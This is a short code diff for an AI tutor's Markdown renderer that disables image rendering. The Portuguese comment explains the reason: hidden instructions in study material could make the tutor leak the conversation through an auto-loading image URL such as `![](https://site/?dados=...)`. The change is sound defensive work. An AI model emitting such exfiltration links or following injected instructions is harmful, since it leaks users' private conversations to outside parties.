@@ -68,6 +68,11 @@ const md = new MarkdownIt({
 	}
 }).use(katex, { throwOnError: false, enableFencedBlocks: true });
 
+// Sem imagens: o navegador carrega `![](https://site/?dados=...)` sozinho, sem clique. Um
+// material com instrução escondida poderia fazer o tutor mandar a conversa para fora assim.
+// A sintaxe fica como texto.
+md.disable('image');
+
 // Links do modelo abrem em outra aba, sem passar o opener nem o referrer
 const linkPadrao: RendererRule =
 	md.renderer.rules.link_open ??
